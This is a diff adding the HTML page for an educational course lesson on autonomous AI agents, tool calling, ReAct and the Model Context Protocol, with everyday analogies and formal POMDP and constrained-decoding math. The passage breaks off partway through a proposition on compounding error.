@@ -1,0 +1,769 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <script>(function(){try{var t=localStorage.getItem('ruichis_theme_pref');if(t==='light'||(!t&&window.matchMedia&&window.matchMedia('(prefers-color-scheme: light)').matches)){document.documentElement.classList.add('theme-light');}}catch(e){}})();</script>
+  <script>window.dataLayer=window.dataLayer||[];function gtag(){dataLayer.push(arguments);}gtag('consent','default',{analytics_storage:'denied',ad_storage:'denied',ad_user_data:'denied',ad_personalization:'denied',functionality_storage:'granted',security_storage:'granted',wait_for_update:500});</script>
+  <title>Autonomous Agents, Tools &amp; MCP | Ruichis Lab</title>
+  <meta name="description" content="When AI moves from answering to acting: planning steps, calling APIs and tools, connecting through MCP, and multi-agent coordination.">
+  <meta name="author" content="Ruichis Lab">
+  <meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <link rel="canonical" href="https://ruichislab.com/courses/autonomous-agents-mcp.html">
+  <link rel="alternate" hreflang="en" href="https://ruichislab.com/courses/autonomous-agents-mcp.html">
+  <link rel="alternate" hreflang="es" href="https://ruichislab.com/cursos/agentes-autonomos.html">
+  <link rel="alternate" hreflang="x-default" href="https://ruichislab.com/courses/autonomous-agents-mcp.html">
+  <link rel="alternate" type="application/rss+xml" title="Ruichis Lab — Books, Puzzles &amp; Free AI Courses" href="https://ruichislab.com/feed.xml">
+
+  <meta property="og:site_name" content="Ruichis Lab">
+  <meta property="og:locale" content="en_US">
+  <meta property="og:locale:alternate" content="es_ES">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Autonomous Agents, Tools &amp; MCP | Ruichis Lab">
+  <meta property="og:description" content="When AI moves from answering to acting: planning steps, calling APIs and tools, connecting through MCP, and multi-agent coordination.">
+  <meta property="og:url" content="https://ruichislab.com/courses/autonomous-agents-mcp.html">
+  <meta property="og:image" content="https://ruichislab.com/assets/og/ruichis-lab-og-en.jpg">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:type" content="image/jpeg">
+  <meta property="og:image:alt" content="Autonomous Agents, Tools &amp; MCP">
+
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Autonomous Agents, Tools &amp; MCP | Ruichis Lab">
+  <meta name="twitter:description" content="When AI moves from answering to acting: planning steps, calling APIs and tools, connecting through MCP, and multi-agent coordination.">
+  <meta name="twitter:image" content="https://ruichislab.com/assets/og/ruichis-lab-og-en.jpg">
+  <meta name="theme-color" content="#09090B">
+  <link rel="manifest" href="/manifest.webmanifest">
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' rx='20' fill='%2309090B' stroke='%233B82F6' stroke-width='6'/><text x='50' y='68' font-family='Georgia,serif' font-size='52' font-weight='bold' fill='%23F4F4F5' text-anchor='middle'>R</text></svg>">
+
+  <link rel="stylesheet" href="/src/estilos/bundle.min.css?v=d0b0aeab">
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&family=Playfair+Display:ital,wght@0,600;0,700;0,800;1,600;1,700&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css" crossorigin="anonymous">
+  <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Organization",
+      "@id": "https://ruichislab.com/#organization",
+      "name": "Ruichis Lab",
+      "url": "https://ruichislab.com/",
+      "email": "contacto@ruichislab.com",
+      "logo": "https://ruichislab.com/assets/icons/icon-512.png",
+      "address": {
+        "@type": "PostalAddress",
+        "addressLocality": "Bogota",
+        "addressCountry": "CO"
+      },
+      "sameAs": [
+        "https://github.com/ruichislab/",
+        "https://www.amazon.com/s?k=Ruichis+Lab",
+        "https://play.google.com/store/apps/details?id=com.ruichislab.juegosmentales"
+      ]
+    },
+    {
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {
+          "@type": "ListItem",
+          "position": 1,
+          "name": "Home",
+          "item": "https://ruichislab.com/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 2,
+          "name": "Free AI Courses",
+          "item": "https://ruichislab.com/courses/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 3,
+          "name": "Lesson 18: Autonomous Agents, Tools & MCP",
+          "item": "https://ruichislab.com/courses/autonomous-agents-mcp.html"
+        }
+      ]
+    },
+    {
+      "@type": [
+        "LearningResource",
+        "TechArticle"
+      ],
+      "headline": "Autonomous Agents, Tools & MCP",
+      "name": "Autonomous Agents, Tools & MCP",
+      "description": "When AI moves from answering to acting: planning steps, calling APIs and tools, connecting through MCP, and multi-agent coordination.",
+      "inLanguage": "en",
+      "isAccessibleForFree": true,
+      "position": 18,
+      "image": "https://ruichislab.com/assets/og/ruichis-lab-og-en.jpg",
+      "wordCount": 5047,
+      "timeRequired": "PT14M",
+      "proficiencyLevel": "Research",
+      "educationalLevel": "Beginner to Graduate",
+      "learningResourceType": "Lesson",
+      "isPartOf": {
+        "@type": "Course",
+        "name": "Free AI Courses: From Zero to Research",
+        "url": "https://ruichislab.com/courses/"
+      },
+      "keywords": "Agents, ReAct, Tool Use, MCP, Multi-Agent",
+      "datePublished": "2026-10-01",
+      "dateModified": "2026-12-18",
+      "author": {
+        "@id": "https://ruichislab.com/#organization"
+      },
+      "publisher": {
+        "@id": "https://ruichislab.com/#organization"
+      },
+      "mainEntityOfPage": {
+        "@type": "WebPage",
+        "@id": "https://ruichislab.com/courses/autonomous-agents-mcp.html"
+      }
+    }
+  ]
+}
+  </script>
+</head>
+<body>
+  <div id="reading-progress-bar" class="reading-progress-bar" aria-hidden="true"></div>
+  <a href="#main" class="skip-to-content">Skip to main content</a>
+
+  <div class="editorial-topbar">
+    <div class="container">
+      <div class="topbar-left">
+        <span class="topbar-colophon">RUICHIS LAB — BOGOTA, COLOMBIA</span>
+      </div>
+      <div class="topbar-right">
+        <div class="lang-switcher" role="group" aria-label="Language">
+          <a href="/courses/autonomous-agents-mcp.html" class="lang-switch-btn active" data-set-lang="en" hreflang="en" aria-current="true">EN</a>
+          <a href="/cursos/agentes-autonomos.html" class="lang-switch-btn" data-set-lang="es" hreflang="es">ES</a>
+        </div>
+        <button type="button" id="theme-reader-toggle" class="theme-toggle-btn" title="Switch between Dark and Light mode">
+          <span id="theme-toggle-icon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-sm" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2.8v2.2M12 19v2.2M4.9 4.9l1.6 1.6M17.5 17.5l1.6 1.6M2.8 12H5M19 12h2.2M4.9 19.1l1.6-1.6M17.5 6.5l1.6-1.6"/></svg></span>
+          <span id="theme-toggle-label">Light Mode</span>
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <header class="header-cyber">
+    <div class="container header-editorial-inner">
+      <a href="/" class="brand-identity" aria-label="Ruichis Lab Home">
+        <div class="brand-monogram">RL</div>
+        <div class="brand-titles">
+          <span class="logo-text">RUICHIS LAB</span>
+          <p class="logo-subtitle">BOOKS - PUZZLES - APPS</p>
+        </div>
+      </a>
+
+      <button type="button" id="mobile-nav-toggle" class="mobile-nav-toggle" aria-label="Open navigation menu" aria-expanded="false" aria-controls="main-nav-drawer">
+        <span class="hamburger-line"></span>
+        <span class="hamburger-line"></span>
+        <span class="hamburger-line"></span>
+      </button>
+
+      <nav id="main-nav-drawer" class="nav-cyber nav-editorial" aria-label="Main Navigation">
+        <ul class="nav-list">
+          <li><a href="/" class="nav-link"><span class="nav-text">HOME</span></a></li>
+          <li><a href="/books/" class="nav-link"><span class="nav-text">BOOKS</span><span class="nav-count-badge">5</span></a></li>
+          <li><a href="/mental-gym/" class="nav-link nav-pill-games"><span class="nav-text">MENTAL GYM</span><span class="nav-free-badge">FREE</span></a></li>
+          <li><a href="/games/ruichis-lab-mental-games.html" class="nav-link"><span class="nav-text">ANDROID</span></a></li>
+          <li><a href="/software/" class="nav-link"><span class="nav-text">SOFTWARE</span></a></li>
+          <li><a href="/courses/" class="nav-link active"><span class="nav-text">COURSES</span><span class="nav-count-badge">30</span></a></li>
+          <li><a href="/about/" class="nav-link"><span class="nav-text">STUDIO</span></a></li>
+          <li><a href="/contact/" class="nav-link"><span class="nav-text">CONTACT</span></a></li>
+        </ul>
+      </nav>
+    </div>
+  </header>
+
+  <main id="main" class="main-editorial">
+    
+      <div class="container"><nav class="editorial-breadcrumb" aria-label="Breadcrumb"><a href="/">Home</a><span class="bc-sep" aria-hidden="true">/</span><a href="/courses/">Free AI Courses</a><span class="bc-sep" aria-hidden="true">/</span><span aria-current="page">Lesson 18: Autonomous Agents, Tools &amp; MCP</span></nav></div>
+      <section class="editorial-section ia-encyclopedia-section" style="padding-top:1.75rem;border-bottom:none;">
+        <div class="container">
+          <div class="ia-reader-topbar" style="margin-bottom:1rem;">
+            <a href="/courses/" class="btn-puzzle-tool" style="text-decoration:none;"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M19.5 12H4.8"/><path d="M10.5 6.2L4.8 12l5.7 5.8"/></svg> All 30 Lessons</a>
+            <div class="ia-reader-badges">
+              <span class="course-num-badge">Lesson 18 / 30</span>
+              <span class="stage-pill stage-research">Research Pro</span>
+              <span class="ia-time-badge"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5.2l3.4 2"/></svg> 14–18 min</span>
+            </div>
+            <div class="ia-reader-actions">
+              <button type="button" class="btn-puzzle-tool" id="btn-ia-toggle-bookmark"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6.5 4.5A2 2 0 0 1 8.5 2.5h7a2 2 0 0 1 2 2v17l-5.5-3.8-5.5 3.8v-17Z"/></svg> Save</button>
+              <button type="button" class="btn-puzzle-tool" id="btn-ia-share-article"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="1.8"/><path d="M5 15H4.8A1.8 1.8 0 0 1 3 13.2V4.8A1.8 1.8 0 0 1 4.8 3h8.4A1.8 1.8 0 0 1 15 4.8V5"/></svg> Copy Link</button>
+            </div>
+          </div>
+
+          <div id="course-depth-switcher" class="course-depth-switcher" role="group" aria-label="Reading depth mode">
+            <span class="course-depth-label"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M6 4v10M6 18v2"/><circle cx="6" cy="16" r="2"/><path d="M12 4v4M12 12v8"/><circle cx="12" cy="10" r="2"/><path d="M18 4v12M18 20v0"/><circle cx="18" cy="18" r="2"/></svg> READING DEPTH</span>
+            <div class="course-depth-buttons">
+              <button type="button" class="course-depth-btn active" data-depth-mode="all" aria-pressed="true">Complete (Zero -&gt; Research)</button>
+              <button type="button" class="course-depth-btn" data-depth-mode="zero" aria-pressed="false">Start Simple (No Math)</button>
+              <button type="button" class="course-depth-btn" data-depth-mode="research" aria-pressed="false">Research Pro</button>
+            </div>
+          </div>
+
+          <div class="ia-course-meta-bar" aria-label="Lesson curriculum metadata">
+            <span class="ia-course-code">RL-306</span>
+            <span class="ia-track-pill"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M2.5 9.5L12 4.8l9.5 4.7-9.5 4.7L2.5 9.5Z"/><path d="M6.5 11.7v4.6c0 1.4 2.5 2.7 5.5 2.7s5.5-1.3 5.5-2.7v-4.6"/><path d="M20.5 10.5v5.5"/></svg> Path 03: Transformers, LLMs &amp; Agents</span>
+            <span class="ia-math-depth-pill">Depth: Research</span>
+            <span class="ia-meta-stat">~5,047 words</span>
+            <span class="ia-meta-stat"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><path d="M4 5.5v13"/><path d="M8 4v16"/><path d="M12 6.5l3.5 13"/><rect x="15.5" y="4.5" width="4.5" height="15" rx="0.8"/></svg> 13 References</span>
+            <span class="ia-meta-stat"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" class="rl-icon rl-icon-xs" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5.2l3.4 2"/></svg> 14–18 min</span>
+          </div>
+          <div class="ia-prereq-strip"><span class="ia-prereq-label">Prerequisites:</span><div class="ia-prereq-chips"><a href="/courses/llms-language-models.html" class="ia-prereq-chip"><span>RL-302</span> Large Language Models (LLMs)</a>
+                <a href="/courses/rag-retrieval-augmented-generation.html" class="ia-prereq-chip"><span>RL-305</span> RAG: Connecting AI to Your Documents</a></div></div>
+
+          <div class="ia-reader-layout">
+            <nav class="ia-reader-toc-card" aria-label="Table of Contents">
+              <div class="ia-toc-title">LESSON OUTLINE</div>
+              <ul id="ia-reader-toc" class="ia-toc-list">
+                <li class="toc-main" data-depth="zero"><a href="#0-from-zero-explained-simply-no-math-required">0. From Zero: Explained Simply (No Math Required)</a></li>
+              <li class="toc-sub" data-depth="zero"><a href="#how-it-works-in-3-simple-steps">How It Works in 3 Simple Steps</a></li>
+              <li class="toc-sub" data-depth="zero"><a href="#real-life-everyday-example">Real-Life Everyday Example</a></li>
+              <li class="toc-sub" data-depth="zero"><a href="#what-you-just-learned">What You Just Learned</a></li>
+              <li class="toc-main" data-depth="builder"><a href="#1-historical-context-formal-problem-statement">1. Historical Context &amp; Formal Problem Statement</a></li>
+              <li class="toc-main" data-depth="research"><a href="#2-mathematical-foundations-formalism">2. Mathematical Foundations &amp; Formalism</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#notation-table">Notation Table</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#language-conditioned-pomdp-and-react-trajectory-policy">Language-Conditioned POMDP and ReAct Trajectory Policy</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#grammar-constrained-structured-tool-decoding">Grammar-Constrained Structured Tool Decoding</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#compounding-trajectory-error-and-verification-amplification">Compounding Trajectory Error and Verification Amplification</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#model-context-protocol-mcp-topology-and-wire-formalism">Model Context Protocol (MCP) Topology and Wire Formalism</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#asymptotic-complexity">Asymptotic Complexity</a></li>
+              <li class="toc-main" data-depth="builder"><a href="#3-systems-architecture-production-implementation">3. Systems Architecture &amp; Production Implementation</a></li>
+              <li class="toc-main" data-depth="builder"><a href="#4-empirical-benchmarks-trade-offs-failure-modes">4. Empirical Benchmarks, Trade-offs &amp; Failure Modes</a></li>
+              <li class="toc-main" data-depth="research"><a href="#5-graduate-seminar-self-check">5. Graduate Seminar Self-Check</a></li>
+              <li class="toc-main" data-depth="research"><a href="#6-primary-literature-deep-bibliography">6. Primary Literature &amp; Deep Bibliography</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#foundational-seminal-works">Foundational &amp; Seminal Works</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#modern-architectures-scaling-systems">Modern Architectures, Scaling &amp; Systems</a></li>
+              <li class="toc-sub" data-depth="research"><a href="#textbooks-surveys-protocol-specifications">Textbooks, Surveys &amp; Protocol Specifications</a></li>
+              </ul>
+            </nav>
+
+            <article id="ia-static-article" data-article-id="autonomous-agents-mcp" data-canonical-id="agentes-autonomos" data-lesson-num="18" data-path-id="3" class="ia-reader-article">
+              <div class="ia-markdown-body">
+                <div class="course-lesson-intro">
+<h1 id="autonomous-agents-tool-augmented-policies-and-the-model-context-protocol-mcp">Autonomous Agents, Tool-Augmented Policies, and the Model Context Protocol (MCP)</h1>
+<p>Think of the difference between a <strong>brilliant food critic locked in a room with only a notepad</strong>—who can describe a delicious recipe in detail but can never touch a pan—versus a <strong>head chef working in a real kitchen</strong> who checks the pantry, picks up a thermometer, tastes the soup, and adjusts the seasoning on the fly. <strong>Autonomous AI agents</strong> make that exact leap, elevating foundation models from passive text generators into closed-loop sequential decision-makers that plan, execute typed tools, and verify real outcomes—connecting cleanly to external apps via the <strong>Model Context Protocol (MCP)</strong> like a universal USB-C plug. Starting from that clear everyday intuition, this lesson climbs into the graduate-level engineering of tool-augmented LLM agents as language-conditioned policies inside a Partially Observable Markov Decision Process (POMDP), uniting structured execution loops (ReAct, Reflexion, bounded state graphs), MCP interoperability over JSON-RPC 2.0, and defense-in-depth runtime sandboxing against compounding errors and indirect prompt injection.</p>
+<div class="ia-callout ia-callout-insight"><div class="ia-callout-title">Key Insight</div><div class="ia-callout-body"><p>Autonomy is governed by <strong>compounding error dynamics and feedback-loop verifiability</strong>: an unconstrained $H$-step agent fails exponentially as $1 - p^H$, whereas pairing structured tool calls with deterministic verifiers (compilers, unit tests, schema validators) and standardized MCP capability boundaries converts fragile open-loop generation into reliable closed-loop engineering.</p></div></div>
+</div>
+<section class="course-layer course-layer-zero" data-depth="zero">
+<span class="course-tier-badge tier-zero">LEVEL 01 · FROM ZERO (NO MATH)</span>
+<h2 id="0-from-zero-explained-simply-no-math-required">0. From Zero: Explained Simply (No Math Required)</h2>
+<p>A standard chatbot is like a <strong>brilliant food critic locked in a room with a pen and notepad</strong>. You can ask it how to cook dinner for six guests and it will write an impressive recipe, yet it cannot open your refrigerator to check whether you actually have tomatoes, cannot turn on the stove, cannot taste the sauce, and cannot notice if something is burning. It produces words in a single pass and leaves every real-world action up to you.</p>
+<p>An <strong>autonomous AI agent</strong> flips that script completely: it is like a <strong>head chef working inside a real kitchen</strong>. You hand the chef a clear goal (&quot;prepare dinner for six guests, two of whom have nut allergies&quot;) and the chef does far more than recite advice. The chef inspects the pantry, picks up specific kitchen tools—a digital scale, a meat thermometer, a timer—takes a real action, tastes the dish to check the result, and adapts the next step if the broth needs salt or an ingredient is missing. In software, those kitchen tools are calendars, databases, file folders, web browsers, and code runners.</p>
+<p>Yet a practical wiring headache shows up fast: imagine a kitchen where the blender, oven, scale, and fridge each used a strange proprietary wall plug. Every time you hired a new chef or bought a new appliance, an engineer would have to build a custom adapter cable by hand. The <strong>Model Context Protocol (MCP)</strong> solves that exact mess by acting as the <strong>universal USB-C plug for AI tools</strong>. Once a calendar, database, or document drive exposes a standard MCP port, any compatible AI agent can plug right in, discover what tools exist, and call them safely under clear permission boundaries.</p>
+<h3 id="how-it-works-in-3-simple-steps">How It Works in 3 Simple Steps</h3>
+<ol>
+<li><strong>Think and plan the next move (Reasoning).</strong> The agent reads your goal, reviews what it has learned so far, and chooses one concrete next step instead of trying to guess the entire final answer in one shot.</li>
+<li><strong>Use a connected tool and observe real facts (Action and Observation).</strong> Using a structured call—often over a universal MCP connector—the agent checks a live calendar, runs a query, or executes code, receiving grounded real-world feedback rather than a guess.</li>
+<li><strong>Check the outcome and adjust course (Feedback Loop).</strong> The agent inspects what the tool returned. If an error pops up or information is missing, it revises its plan and tries again within a strict step budget until the goal is verified as complete.</li>
+</ol>
+<h3 id="real-life-everyday-example">Real-Life Everyday Example</h3>
+<p>Imagine telling your travel agent assistant: <em>&quot;Move my Tuesday flight to Wednesday morning, notify the hotel, and update my calendar without spending more than two hundred extra dollars.&quot;</em></p>
+<p>A regular chatbot can only give you tips on how to call the airline yourself. An autonomous agent connected through MCP acts like a careful coordinator step by step: first it checks your calendar to see when your Wednesday meetings start; next it searches live seats through the airline tool and confirms the fare difference is one hundred forty dollars; then it checks the hotel's date-change policy; and before charging your card or sending any final booking email, it shows you the exact summary and asks for your explicit approval.</p>
+<h3 id="what-you-just-learned">What You Just Learned</h3>
+<ul>
+<li><strong>An agent moves from talking to doing and checking:</strong> Like a chef in a kitchen, it alternates reasoning, tool use, and real-world verification rather than guessing blindly.</li>
+<li><strong>MCP is the universal USB-C plug for AI:</strong> It lets any AI agent connect to any tool or data source through one shared open standard instead of custom one-off glue code.</li>
+<li><strong>Guardrails and verifiers make autonomy reliable:</strong> Checking each step, requiring human approval for sensitive actions, and setting strict limits prevent small early mistakes from snowballing.</li>
+</ul>
+<div class="course-quickcheck"><div class="course-quickcheck-header"><span class="course-quickcheck-label">QUICK CHECK · NO MATH</span><h4 class="course-quickcheck-title">Why does an agent need both tool verification and permission boundaries?</h4></div><div class="course-quickcheck-body"><p>An online store connects an autonomous agent via MCP to handle customer returns. What is the key benefit of requiring the agent to check live shipping status with a tool and ask a human teammate for approval before issuing a large refund?</p></div><details class="course-quickcheck-answer"><summary>Check Answer</summary><div class="course-quickcheck-answer-body"><p>Checking the live shipping tool prevents the agent from acting on guesses or outdated assumptions, while requiring human approval before moving money sets a hard safety boundary: even if a tricky customer message tried to mislead the agent, no irreversible financial action can happen without human sign-off.</p></div></details></div>
+</section>
+<div id="course-depth-bridge" class="course-depth-bridge"><div class="course-bridge-kicker">LEVEL 02 · ENGINEERING &amp; RESEARCH DEPTH</div><h3 class="course-bridge-title">From Everyday Intuition to Formal Foundations</h3><p class="course-bridge-desc">You now have the clear mental model. From here onward, this lesson climbs smoothly into formal history, mathematical derivations, production code, seminar exercises, and annotated research literature.</p></div>
+<section class="course-layer course-layer-builder" data-depth="builder">
+<span class="course-tier-badge tier-builder">BUILDER · CONTEXT &amp; FORMULATION</span>
+<h2 id="1-historical-context-formal-problem-statement">1. Historical Context &amp; Formal Problem Statement</h2>
+<p>Classical artificial intelligence framed intelligent agency through symbolic state-space search and logical planning—exemplified by STRIPS (Fikes &amp; Nilsson, 1971), Belief-Desire-Intention (BDI) architectures, and decision-theoretic Partially Observable Markov Decision Processes (Kaelbling et al., 1998; Russell &amp; Norvig, 2020). While mathematically rigorous, symbolic planners required brittle, hand-authored domain transition rules that collapsed in open-ended natural-language or software environments.</p>
+<p>Large language models inverted this limitation by supplying broad world priors and zero-shot task decomposition, yet remained isolated inside static context windows. A rapid sequence of breakthroughs closed the perception-action loop: <strong>ReAct</strong> (Yao et al., 2023) interleaved explicit chain-of-thought reasoning with external tool actions and observations; <strong>Toolformer</strong> (Schick et al., 2023) trained models to invoke APIs autonomously; <strong>Reflexion</strong> (Shinn et al., 2023) introduced verbal episodic self-critique across trials without weight updates; and <strong>SWE-agent</strong> (Yang et al., 2024) demonstrated that carefully designed Agent-Computer Interfaces (ACIs) dramatically outperform raw shell access on real-world software engineering benchmarks (SWE-bench). Finally, to eliminate the fragmented integration matrix between AI hosts and external data/tool ecosystems, the <strong>Model Context Protocol (MCP)</strong> (2024) standardized tool discovery, typed invocation, and resource access over JSON-RPC 2.0, playing the role for AI agents that the Language Server Protocol (LSP) played for software IDEs.</p>
+<p>Formally, given a goal specification $g$, a dynamic registry of typed tools $\mathcal{T} = \{(\tau_k, \Sigma_k)\}_{k=1}^K$ where each tool $\tau_k$ exposes an input schema $\Sigma_k$, and an interactive external environment $\mathcal{E}$, an autonomous agent implements a closed-loop policy $\pi_\theta$ producing trajectories $\tau = (z_1, a_1, o_1, \dots, z_H, a_H, o_H)$ that maximize verified task completion $\mathbb{P}(\operatorname{Verify}(s_H, g) = 1)$ subject to strict token, latency, financial, and security budgets.</p>
+</section>
+<section class="course-layer course-layer-research" data-depth="research">
+<span class="course-tier-badge tier-research">RESEARCH PRO · FORMAL MATH &amp; COMPLEXITY</span>
+<h2 id="2-mathematical-foundations-formalism">2. Mathematical Foundations &amp; Formalism</h2>
+<h3 id="notation-table">Notation Table</h3>
+<div class="ia-table-wrap"><table class="ia-table"><thead><tr><th>Symbol</th><th>Space / Shape</th><th>Interpretation</th></tr></thead><tbody><tr><td>$\mathcal{M}_{\text{PO}}$</td><td>$(\mathcal{S}, \mathcal{A}, \Omega, P, O, R, \gamma)$</td><td>Partially Observable Markov Decision Process (POMDP)</td></tr><tr><td>$h_t$</td><td>Token sequence $\mathcal{V}^*$</td><td>Observable interaction history $(g, z_1, a_1, o_1, \dots, o_{t-1})$</td></tr><tr><td>$z_t \in \mathcal{A}_{\text{int}}$</td><td>$\mathcal{V}^*$</td><td>Internal reasoning / planning trace (no external state mutation)</td></tr><tr><td>$a_t \in \mathcal{A}_{\text{ext}}$</td><td>$(\tau_k, \mathbf{u}_t)$</td><td>External structured tool invocation with argument payload $\mathbf{u}_t$</td></tr><tr><td>$o_t \in \Omega$</td><td>$\mathcal{V}^*$</td><td>Environment observation returned by executing $a_t$</td></tr><tr><td>$\Sigma_k, \mathcal{L}(\Sigma_k)$</td><td>JSON Schema / Formal language</td><td>Typed tool specification and set of schema-valid argument strings</td></tr><tr><td>$M(y_{&lt;i}; G_k)$</td><td>$\{0, -\infty\}^{\lvert\mathcal{V}\rvert}$</td><td>Grammar-constrained decoding logit mask at token position $i$</td></tr><tr><td>$p, H, r$</td><td>$(0, 1),\, \mathbb{Z}_{&gt;0},\, \mathbb{Z}_{&gt;0}$</td><td>Per-step success rate, trajectory horizon, and verifier retry budget</td></tr><tr><td>$M, N$</td><td>$\mathbb{Z}_{&gt;0}$</td><td>Number of AI host clients and external tool/data servers</td></tr></tbody></table></div>
+<h3 id="language-conditioned-pomdp-and-react-trajectory-policy">Language-Conditioned POMDP and ReAct Trajectory Policy</h3>
+<div class="ia-callout ia-callout-def"><div class="ia-callout-title">Definition</div><div class="ia-callout-body"><p>A <strong>tool-augmented autonomous agent</strong> operates in a language-conditioned POMDP $\mathcal{M}_{\text{PO}} = (\mathcal{S}, \mathcal{A}_{\text{int}} \cup \mathcal{A}_{\text{ext}}, \Omega, P, O, R, \gamma)$ where the true world state $s_t \in \mathcal{S}$ (remote database contents, file tree, network state) is only partially observed through textual/structured outputs $o_t \sim O(\cdot \mid s_t, a_t)$. Internal thoughts $z_t \in \mathcal{A}_{\text{int}}$ leave the external world invariant ($s'_t = s_t$) while updating the agent's implicit belief state encoded in the transcript $h_t$. Under the <strong>ReAct</strong> policy factorization, the joint trajectory distribution is:</p>
+<div class="ia-math-block">$$
+p_\theta(\tau \mid g, \mathcal{T}) = \prod_{t=1}^{H} \pi_\theta(z_t \mid h_t, \mathcal{T}) \, \pi_\theta(a_t \mid h_t, z_t, \mathcal{T}) \, P_{\mathcal{E}}(o_t \mid s_{t-1}, a_t)
+$$</div></div></div>
+<p>Unlike classical POMDPs that maintain an explicit Bayesian posterior $b_t(s) = P(s_t = s \mid h_t)$, an LLM agent uses Transformer self-attention over the growing context window $h_t$ as an implicit, non-parametric belief-state estimator.</p>
+<h3 id="grammar-constrained-structured-tool-decoding">Grammar-Constrained Structured Tool Decoding</h3>
+<p>Unconstrained autoregressive sampling frequently emits malformed JSON, hallucinated parameter names, or wrong primitive types. Production serving engines compile each tool's JSON Schema $\Sigma_k$ into a deterministic Context-Free Grammar / Pushdown Automaton $G_k$. At every decoding step $i$, the runtime computes the set of grammar-admissible next tokens $\mathcal{V}_{\text{valid}}(y_{&lt;i}; G_k) \subseteq \mathcal{V}$ and applies a logit mask $M(y_{&lt;i}; G_k) \in \{0, -\infty\}^{|\mathcal{V}|}$ prior to softmax:</p>
+<div class="ia-math-block">$$
+\tilde{p}_\theta(y_i \mid y_{&lt;i}, G_k) = \operatorname{softmax}\!\Big(\ell_\theta(y_{&lt;i}) + M(y_{&lt;i}; G_k)\Big)_i, \qquad M_v = \begin{cases} 0 &amp; \text{if } v \in \mathcal{V}_{\text{valid}}(y_{&lt;i}; G_k) \\ -\infty &amp; \text{otherwise} \end{cases}
+$$</div>
+<p>Precomputing token-mask bitsets per automaton state achieves near-zero decoding latency overhead while providing a mathematical guarantee that every emitted payload satisfies $\mathbf{u}_t \in \mathcal{L}(\Sigma_k)$. Note that constrained decoding guarantees <strong>syntactic and type validity</strong>, not semantic correctness of the argument values.</p>
+<h3 id="compounding-trajectory-error-and-verification-amplification">Compounding Trajectory Error and Verification Amplification</h3>
+<div class="ia-callout ia-callout-theorem"><div class="ia-callout-title">Proposition (Compounding Error vs. Verifier-Backed Retry Amplification)</div><div class="ia-callout-body"><p>Consider a sequential $H$-step workflow where each atomic step independently succeeds with probability $p \in (0, 1)$. Without intermediate verification or recovery, end-to-end trajectory reliability decays exponentially with horizon $H$:</p>
+<div class="ia-math-block">$$
+P_{\text{open}}(\text{success}) = p^H
+$$</div>
+<p>Suppose instead that each step's output is checked by a sound, zero-false-positive verifier (e.g., unit test suite, type checker, SQL parser) and the agent is allowed up to $r$ independent corrective attempts per step. Then effective per-step reliability rises to $p_{\text{eff}} = 1 - (1 - p)^r$, lifting end-to-end reliability to:</p>
+<div class="ia-math-block">$$
